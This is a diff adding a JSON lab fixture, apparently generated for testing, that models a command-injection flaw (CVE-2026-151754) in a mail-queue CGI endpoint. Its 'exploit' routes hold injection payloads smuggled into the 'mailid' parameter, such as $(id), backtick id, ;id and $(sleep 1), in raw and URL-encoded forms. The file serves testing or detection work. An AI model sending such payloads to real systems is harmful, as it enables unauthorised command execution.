@@ -1,0 +1,124 @@
+{
+  "cve": "CVE-2026-151754",
+  "endpoint": {
+    "param": "mailid",
+    "path": "/cgi-mod/mailq.cgi",
+    "template": "cat /var/log/mailq/{value}"
+  },
+  "generated_by": "lab/barracuda-151754/gen_store_entry.py",
+  "routes": [
+    {
+      "declared_by": [],
+      "kind": "static",
+      "method": "GET",
+      "request": "/"
+    },
+    {
+      "declared_by": [],
+      "kind": "static",
+      "method": "GET",
+      "request": "/cgi-mod/index.cgi"
+    },
+    {
+      "declared_by": [],
+      "kind": "static",
+      "method": "GET",
+      "request": "/favicon.ico"
+    },
+    {
+      "declared_by": [
+        "esg_mail_log_route"
+      ],
+      "kind": "endpoint",
+      "method": "GET",
+      "request": "/cgi-mod/mailq.cgi"
+    },
+    {
+      "declared_by": [
+        "esg_mail_log_route"
+      ],
+      "kind": "endpoint",
+      "method": "GET",
+      "request": "/cgi-mod/mailq.cgi?mailid=1001"
+    },
+    {
+      "declared_by": [
+        "esg_mail_log_route"
+      ],
+      "kind": "endpoint",
+      "method": "GET",
+      "request": "/cgi-mod/mailq.cgi?mailid=1002"
+    },
+    {
+      "declared_by": [
+        "esg_mail_log_route"
+      ],
+      "kind": "endpoint",
+      "method": "GET",
+      "request": "/cgi-mod/mailq.cgi?mailid=1003"
+    },
+    {
+      "declared_by": [
+        "esg_mail_log_route",
+        "esg_mail_log_command_payload"
+      ],
+      "kind": "exploit",
+      "method": "GET",
+      "request": "/cgi-mod/mailq.cgi?mailid=$(id)"
+    },
+    {
+      "declared_by": [
+        "esg_mail_log_route",
+        "esg_mail_log_command_payload"
+      ],
+      "kind": "exploit",
+      "method": "GET",
+      "request": "/cgi-mod/mailq.cgi?mailid=%24%28id%29"
+    },
+    {
+      "declared_by": [
+        "esg_mail_log_route",
+        "esg_mail_log_command_payload"
+      ],
+      "kind": "exploit",
+      "method": "GET",
+      "request": "/cgi-mod/mailq.cgi?mailid=%60id%60"
+    },
+    {
+      "declared_by": [
+        "esg_mail_log_route",
+        "esg_mail_log_command_payload"
+      ],
+      "kind": "exploit",
+      "method": "GET",
+      "request": "/cgi-mod/mailq.cgi?mailid=`id`"
+    },
+    {
+      "declared_by": [
+        "esg_mail_log_route",
+        "esg_mail_log_command_payload"
+      ],
+      "kind": "exploit",
+      "method": "GET",
+      "request": "/cgi-mod/mailq.cgi?mailid=x%3Bid"
+    },
+    {
+      "declared_by": [
+        "esg_mail_log_route",
+        "esg_mail_log_command_payload"
+      ],
+      "kind": "exploit",
+      "method": "GET",
+      "request": "/cgi-mod/mailq.cgi?mailid=x;id"
+    },
+    {
+      "declared_by": [
+        "esg_mail_log_route",
+        "esg_mail_log_command_payload"
+      ],
+      "kind": "exploit",
+      "method": "GET",
+      "request": "/cgi-mod/mailq.cgi?mailid=%24%28sleep%201%29"
+    }
+  ]
+}
